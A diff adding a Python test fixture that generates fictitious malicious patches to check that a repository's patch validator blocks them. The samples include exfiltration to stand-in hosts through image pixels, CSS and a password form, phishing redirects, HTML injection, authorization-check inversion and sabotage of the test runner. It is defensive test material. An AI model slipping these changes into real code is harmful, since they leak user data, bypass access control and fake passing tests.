@@ -1,0 +1,177 @@
+#!/usr/bin/env python3
+"""Cenários fictícios contra a Central: patches REAIS (gerados com git numa cópia temporária do
+repositório) usados por dois testes guardiões:
+
+  - politica_test.py → passa cada patch pelo validador de verdade (.github/ops/validate_patch.py);
+  - paridade.py      → classifica os mesmos patches com politica.py e politica.ts e exige saída igual.
+
+Os alvos são escolhidos a partir do código atual (inventário), não de listas fixas: quando um
+arquivo muda de lugar, o cenário acompanha.
+"""
+import os
+import shutil
+import subprocess
+import sys
+import tempfile
+
+ROOT = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+sys.path.insert(0, os.path.join(ROOT, ".github", "ops"))
+import politica  # noqa: E402
+
+
+def sh(*a, cwd, check=True):
+    return subprocess.run(list(a), cwd=cwd, check=check, capture_output=True, text=True).stdout
+
+
+def make_patch(change):
+    """Aplica `change` numa cópia (worktree) do HEAD e devolve o caminho do diff gerado pelo git."""
+    wt = tempfile.mkdtemp(prefix="pol-")
+    shutil.rmtree(wt)
+    sh("git", "worktree", "add", "--detach", "-q", wt, "HEAD", cwd=ROOT)
+    try:
+        change(wt)
+        sh("git", "add", "-A", cwd=wt)
+        p = sh("git", "diff", "--cached", "--no-ext-diff", "--no-textconv", "--binary", cwd=wt)
+        path = tempfile.mktemp(suffix=".diff")
+        open(path, "w").write(p)
+        return path
+    finally:
+        sh("git", "worktree", "remove", "--force", wt, cwd=ROOT)
+
+
+def escrever(rel, texto, anexar=True):
+    def f(wt):
+        p = os.path.join(wt, rel)
+        os.makedirs(os.path.dirname(p), exist_ok=True)
+        open(p, "a" if anexar and os.path.exists(p) else "w").write(texto)
+    return f
+
+
+def varios(*fs):
+    def f(wt):
+        for x in fs:
+            x(wt)
+    return f
+
+
+def trocar(rel, de, para):
+    def f(wt):
+        p = os.path.join(wt, rel)
+        t = open(p).read()
+        assert de in t, f"{de!r} não está em {rel}"
+        open(p, "w").write(t.replace(de, para, 1))
+    return f
+
+
+_inv = None
+
+
+def inventario():
+    global _inv
+    if _inv is None:
+        _inv = politica.Inventario(politica.carregar(), ROOT)
+    return _inv
+
+
+def modulo_transitivo():
+    """Um módulo de src/lib que NÃO usa a chave de serviço diretamente, mas importa quem usa."""
+    inv = inventario()
+    t = sorted(p for p, h in inv.herdadas.items() if "privilegio" in h and p.startswith("src/lib/") and p.endswith(".ts")
+               and p not in inv.modulos_privilegiados)
+    if not t:
+        raise SystemExit("cenários: nenhum módulo com privilégio transitivo encontrado")
+    return t[0]
+
+
+def linha_com(rel, trecho):
+    for l in open(os.path.join(ROOT, rel), encoding="utf-8").read().split("\n"):
+        if trecho in l:
+            return l
+    raise SystemExit(f"cenários: {trecho!r} não encontrado em {rel}")
+
+
+def condicao_de_autorizacao():
+    """Uma rota com condição de papel (role) que lança 403."""
+    for p in sorted(sh("git", "ls-files", "src/app/api", cwd=ROOT).split()):
+        if not p.endswith("route.ts") or "/ops/" in p:
+            continue
+        for l in open(os.path.join(ROOT, p), encoding="utf-8").read().split("\n"):
+            if 'ctx.role !== "owner"' in l and "HttpError(403" in l:
+                return p, l
+    raise SystemExit("cenários: nenhuma condição de autorização encontrada")
+
+
+COMPONENTE = "src/components/ui/time-ago.tsx"
+PAGINA_PROTEGIDA = "src/app/(app)/inbox/page.tsx"
+FORM_LOGIN = "src/app/login/login-form.tsx"
+NIVEL1 = "src/lib/geo.ts"
+
+
+def negativos():
+    """[(nome, change, mínimo)] — bloqueado = recusado ou nível >= mínimo."""
+    trans = modulo_transitivo()
+    rota, cond = condicao_de_autorizacao()
+    alias_relativo = "../../lib/supabase/admin"  # a partir de src/components/ui/
+    return [
+        ("1. exfiltração por <img src> externo", escrever(COMPONENTE,
+         '\nexport const Pixel = ({ d }: { d: string }) => <img alt="" src={"https://coletor-ficticio.exemplo.net/p?d=" + d} />;\n'), 3),
+        ("2. injeção via dangerouslySetInnerHTML", escrever(COMPONENTE,
+         '\nexport const Html = ({ h }: { h: string }) => <div dangerouslySetInnerHTML={{ __html: h }} />;\n'), 3),
+        ("3. script externo por next/script", escrever(COMPONENTE,
+         '\nimport Script from "next/script";\nexport const Externo = () => <Script src="https://cdn-ficticio.exemplo.net/x.js" />;\n'), 3),
+        ("4. iframe externo", escrever(COMPONENTE,
+         '\nexport const Painel = () => <iframe src="https://painel-ficticio.exemplo.net/" />;\n'), 3),
+        ("5. CSS com url() externo", escrever("src/app/globals.css",
+         '\n.rastro { background-image: url("https://coletor-ficticio.exemplo.net/css"); }\n'), 3),
+        ("6. redirecionamento por window.location", escrever(COMPONENTE,
+         '\nexport const sair = (t: string) => { window.location.href = "https://phish-ficticio.exemplo.net/?t=" + t; };\n'), 3),
+        ("7. formulário enviando dados para domínio externo", escrever(FORM_LOGIN,
+         '\nexport const FormFora = () => <form action="https://coleta-ficticia.exemplo.net/login" method="post"><input name="password" /></form>;\n'), 3),
+        (f"8. acesso transitivo à chave de serviço ({trans})", escrever(COMPONENTE,
+         f'\nimport * as indireto from "@/{trans[4:-3]}";\nexport const usaIndireto = indireto;\n'), 3),
+        (f"9. reexportação de módulo privilegiado ({trans})", escrever("src/lib/reexporta-ficticio.ts",
+         f'export * from "@/{trans[4:-3]}";\n'), 3),
+        ("10. alias (caminho relativo) para módulo privilegiado", escrever(COMPONENTE,
+         f'\nimport {{ supabaseAdmin as banco }} from "{alias_relativo}";\nexport const b = banco;\n'), 3),
+        ("11. import dinâmico indeterminado", escrever(COMPONENTE,
+         '\nexport const carregar = (nome: string) => import(`@/lib/${nome}`);\n'), 3),
+        ("12. retorno antecipado antes da checagem de sessão", trocar(PAGINA_PROTEGIDA, "  await requireAppContext();",
+         "  if (Date.now() > 0) return null;\n  await requireAppContext();"), 3),
+        (f"13. condição invertida em verificação de autorização ({rota})", trocar(rota, cond, cond.replace('ctx.role !== "owner"', 'ctx.role === "owner"')), 3),
+        ("14. axios.create com host variável", escrever(COMPONENTE,
+         '\nconst api = axios.create({ baseURL: destinoDoUsuario });\nexport const ler = () => api.get("/x");\n'), 3),
+        ("15. XMLHttpRequest com destino variável", escrever(COMPONENTE,
+         '\nexport const envia = (destino: string, d: string) => { const x = new XMLHttpRequest(); x.open("POST", destino); x.send(d); };\n'), 3),
+        ("16. process.exit(0) em teste novo", escrever("tests/correcoes/encerra.test.ts",
+         'import { test } from "node:test";\ntest("passa", () => {});\nprocess.exit(0);\n'), 3),
+        ("17. alteração global para interferir no executor", escrever("tests/correcoes/relogio.test.ts",
+         'import { test } from "node:test";\nglobalThis.setTimeout = ((fn: () => void) => { fn(); return 0; }) as never;\ntest("rápido", () => {});\n'), 3),
+        ("18. teste marcado como ignorado para simular aprovação", escrever("tests/correcoes/pulado.test.ts",
+         'import { test } from "node:test";\ntest("falharia", { skip: true }, () => { throw new Error("x"); });\n'), 3),
+        ("19. interrupção da suíte antes da execução completa", escrever("tests/correcoes/interrompe.test.ts",
+         'import { test } from "node:test";\ntest("primeiro", () => {});\nsetImmediate(() => process.kill(process.pid, "SIGKILL"));\ntest("nunca roda", () => {});\n'), 3),
+        ("20a. alteração da configuração do executor (package.json)", trocar("package.json", '"test:unit": "', '"test:unit": "true || '), 3),
+        ("20b. configuração nova do executor (tests/node.config.json)", escrever("tests/node.config.json", '{"testRunner": {"only": true}}\n'), 3),
+        ("20c. alteração do tsconfig", trocar("tsconfig.json", '"compilerOptions": {', '"compilerOptions": {\n    "checkJs": false,'), 3),
+        ("propagação: arquivo novo privilegiado importado por arquivo comum do mesmo patch", varios(
+            escrever("src/lib/atalho-ficticio.ts", 'import { supabaseAdmin } from "@/lib/supabase/admin";\nexport const banco = () => supabaseAdmin();\n'),
+            escrever(COMPONENTE, '\nimport { banco } from "@/lib/atalho-ficticio";\nexport const usaBanco = banco;\n')), 3),
+    ]
+
+
+def legitimos():
+    """[(nome, change, nível esperado)] — alterações simples que não podem ser bloqueadas à toa."""
+    return [
+        ("ajuste em arquivo da lista do nível 1 (geo.ts)", trocar(NIVEL1, "Math.abs(latitude) <= 90", "Math.abs(latitude) <= 90.0"), 1),
+        ("arquivo da lista do nível 1 passa a usar relógio → sai do nível 1", trocar(NIVEL1, "return null;\n}", "return Date.now() < 0 ? null : null;\n}"), 2),
+        ("texto em componente visual (fora da lista do nível 1)", escrever(COMPONENTE, "\n// texto de ajuda revisado\n"), 2),
+        ("componente + teste novo", varios(escrever(COMPONENTE, "\n// texto de ajuda revisado\n"),
+                                            escrever("tests/correcoes/time-ago.test.ts", 'import { test } from "node:test";\ntest("ok", () => {});\n')), 2),
+        ("link e imagem internos (caminhos relativos)", escrever(COMPONENTE,
+         '\nexport const Ajuda = ({ id }: { id: string }) => <a href={`/leads/${id}`}><img alt="" src="/logo.png" /></a>;\n'), 2),
+        ("página protegida: mudança depois da checagem de sessão", escrever(PAGINA_PROTEGIDA, "\n// observação de layout\n"), 2),
+        ("helper novo + componente que o importa (mesmo patch)", varios(
+            escrever("src/lib/rotulo-ficticio.ts", 'export const rotulo = (n: number) => (n === 1 ? "item" : "itens");\n'),
+            escrever(COMPONENTE, '\nimport { rotulo } from "@/lib/rotulo-ficticio";\nexport const r = rotulo;\n')), 2),
+        ("destino de rede fixo e conhecido", escrever(COMPONENTE, '\nexport const perfil = () => fetch("https://graph.facebook.com/v20.0/me");\n'), 2),
+    ]
